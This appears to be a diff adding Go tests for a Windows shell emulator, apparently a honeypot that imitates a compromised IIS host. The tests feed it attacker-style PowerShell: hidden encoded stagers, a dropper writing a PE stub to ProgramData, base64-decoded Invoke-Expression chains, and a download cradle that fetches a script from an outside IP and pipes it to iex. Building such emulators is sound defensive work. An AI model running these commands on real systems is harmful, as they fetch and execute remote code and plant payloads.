@@ -1,0 +1,125 @@
+package winshell
+
+import (
+	"encoding/base64"
+	"strings"
+	"testing"
+)
+
+// psEnc is a powershell -enc command line for script, as stagers send it.
+func psEnc(script string) string {
+	return "powershell -nop -w hidden -enc " + base64.StdEncoding.EncodeToString(utf16le(script))
+}
+
+// The dropper writes in C:\ProgramData with PowerShell and reads the files back, also in a later run.
+func TestPSWrite(t *testing.T) {
+	h := testHost(t)
+	script := strings.Join([]string{
+		`'PSRUN' | Out-File C:/ProgramData/wuauclt.ack`,
+		`Set-Content -Path "$env:ProgramData\s.txt" -Value 'one','two'`,
+		`Add-Content $env:ProgramData\s.txt three`,
+		`$p = Join-Path $env:ProgramData 'w.txt'`,
+		`[IO.File]::WriteAllText($p, "x=$env:COMPUTERNAME")`,
+		`[System.IO.File]::AppendAllText('C:\ProgramData\w.txt', '!')`,
+		`Out-File -FilePath (Join-Path -Path $env:ProgramData -ChildPath u8.txt) -InputObject 'abc' -Encoding UTF8`,
+		`$b = [Convert]::FromBase64String('TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAAAAAAA=')`,
+		`[IO.File]::WriteAllBytes("$env:ProgramData\u.bin", $b)`,
+		`Get-Content C:\ProgramData\wuauclt.ack`,
+		`[IO.File]::ReadAllText($p)`,
+		`$t = Get-Content -Path C:\ProgramData\s.txt`,
+		`$t`,
+		`$env:ProgramData`,
+		`'done'`,
+		`Join-Path C:/ProgramData/ /Agent`,
+		`[IO.Path]::Combine($env:ProgramData, 'Agent', 'cfg.ini')`,
+	}, "\n")
+	o := Run(h, psEnc(script), nil)
+	out := strings.ReplaceAll(o.Stdout, "\r\n", "\n")
+	if want := "PSRUN\nx=BWP-WEB01!\none\ntwo\nthree\nC:\\ProgramData\ndone\nC:\\ProgramData\\Agent\nC:\\ProgramData\\Agent\\cfg.ini\n"; out != want || o.Stderr != "" || o.Exit != 0 {
+		t.Fatalf("exit %d\nstdout %q\nwant   %q\nstderr %s", o.Exit, out, want, o.Stderr)
+	}
+	for p, want := range map[string]struct {
+		data string
+		size int64
+	}{
+		`C:\ProgramData\wuauclt.ack`: {"PSRUN\r\n", 16},           // Out-File: UTF-16LE with a BOM
+		`C:\ProgramData\s.txt`:       {"one\r\ntwo\r\nthree\r\n", 17}, // Set-Content and Add-Content: ANSI
+		`C:\ProgramData\w.txt`:       {"x=BWP-WEB01!", 12},          // File.WriteAllText: UTF-8, no BOM
+		`C:\ProgramData\u8.txt`:      {"abc\r\n", 8},                // -Encoding UTF8: with a BOM
+	} {
+		if c := h.Changes[p]; c.Data != want.data || c.Size != want.size || !strings.EqualFold(c.Meta, `iis apppool\bwpay`) {
+			t.Errorf("%s: %q size %d owner %q, want %q size %d", p, c.Data, c.Size, c.Meta, want.data, want.size)
+		}
+	}
+	if c := h.Changes[`C:\ProgramData\u.bin`]; c.Data != "" || c.Size != 32 || c.SHA256 == "" || c.Exe == nil || c.Exe.Kind != "pe" {
+		t.Errorf("u.bin: %+v", c)
+	}
+	h2 := testHost(t)
+	h2.Apply(h.Changes)
+	if o := Run(h2, `type C:\ProgramData\wuauclt.ack`, nil); o.Stdout != "PSRUN\r\n" {
+		t.Errorf("a later run reads back %q %q", o.Stdout, o.Stderr)
+	}
+}
+
+// Invoke-Expression runs decoded text statement by statement here; nothing is executed.
+func TestPSInvokeExpression(t *testing.T) {
+	inner := `'PSRUN' | Out-File C:/ProgramData/wuauclt.ack; whoami`
+	b64 := base64.StdEncoding.EncodeToString([]byte(inner))
+	b64u := base64.StdEncoding.EncodeToString(utf16le(inner))
+	for _, script := range []string{
+		`$c = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('` + b64 + `')); iex $c`,
+		`IEX ([System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String("` + b64u + `")))`,
+		`[Text.Encoding]::ASCII.GetString([Convert]::FromBase64String('` + b64 + `')) | Invoke-Expression`,
+		`Invoke-Expression -Command "iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('` + b64 + `')))"`,
+	} {
+		h := testHost(t)
+		o := Run(h, psEnc(script), nil)
+		if o.Stdout != "iis apppool\\bwpay\r\n" || o.Stderr != "" || h.Changes[`C:\ProgramData\wuauclt.ack`].Data != "PSRUN\r\n" {
+			t.Errorf("%s:\n%q %q", script, o.Stdout, o.Stderr)
+		}
+	}
+	// layers past psIexDepth, and text with a statement the emulator does not know, go to the model whole
+	deep := `whoami`
+	for range psIexDepth + 1 {
+		deep = `iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('` + base64.StdEncoding.EncodeToString([]byte(deep)) + `')))`
+	}
+	for _, script := range []string{deep, `iex 'whoami; Add-Type -TypeDefinition x'`} {
+		o := Run(testHost(t), psEnc(script), nil)
+		if len(o.Uncovered) != 1 || !strings.Contains(o.Stderr, "malicious content") {
+			t.Errorf("%.60s: uncovered %v\n%s", script, o.Uncovered, o.Stderr)
+		}
+	}
+	// a download piped to iex fails at the download
+	o := Run(testHost(t), psEnc(`(New-Object Net.WebClient).DownloadString('http://203.0.113.7/a.ps1') | iex`), nil)
+	if len(o.Targets) == 0 || !strings.Contains(o.Stderr, "Unable to connect to the remote server") {
+		t.Errorf("download | iex: %v %q", o.Targets, o.Stderr)
+	}
+}
+
+// Writes the identity may not make fail as PowerShell reports them, and the script goes on.
+func TestPSWriteErrors(t *testing.T) {
+	cases := []struct{ script, want string }{
+		{`'x' | Out-File C:\ProgramData\Microsoft\x.txt`, "Out-File : Access to the path 'C:\\ProgramData\\Microsoft\\x.txt' is denied."},
+		{`Set-Content C:\ProgramData\No\x.txt 'x'`, "Set-Content : Could not find a part of the path 'C:\\ProgramData\\No\\x.txt'."},
+		{`Add-Content -Path C:\Windows\x.txt -Value x`, "PermissionDenied: (C:\\Windows\\x.txt:String) [Add-Content], UnauthorizedAccessException"},
+		{`[IO.File]::WriteAllText('C:\Windows\win.ini', 'x')`, `Exception calling "WriteAllText" with "2" argument(s): "Access to the path 'C:\Windows\win.ini' is denied."`},
+		{`[IO.File]::ReadAllText('C:\ProgramData\none.txt')`, `Exception calling "ReadAllText" with "1" argument(s): "Could not find file 'C:\ProgramData\none.txt'."`},
+		{`[Convert]::FromBase64String('a')`, "FormatException"},
+	}
+	for _, c := range cases {
+		h := testHost(t)
+		o := Run(h, psEnc(c.script+"; whoami"), nil)
+		if !strings.Contains(o.Stderr, c.want) || o.Stdout != "iis apppool\\bwpay\r\n" || len(o.Uncovered) != 0 {
+			t.Errorf("%s:\n%q\n%s", c.script, o.Stdout, o.Stderr)
+		}
+		for p := range h.Changes {
+			if !strings.HasPrefix(strings.ToLower(p), `c:\programdata\`) {
+				continue
+			}
+			t.Errorf("%s: wrote %s", c.script, p)
+		}
+	}
+	if o := Run(testHost(t), psEnc(`'x' | Out-File C:\Windows\x.txt -ErrorAction SilentlyContinue`), nil); o.Stderr != "" || o.Exit != 1 {
+		t.Errorf("-ErrorAction SilentlyContinue: exit %d %q", o.Exit, o.Stderr)
+	}
+}
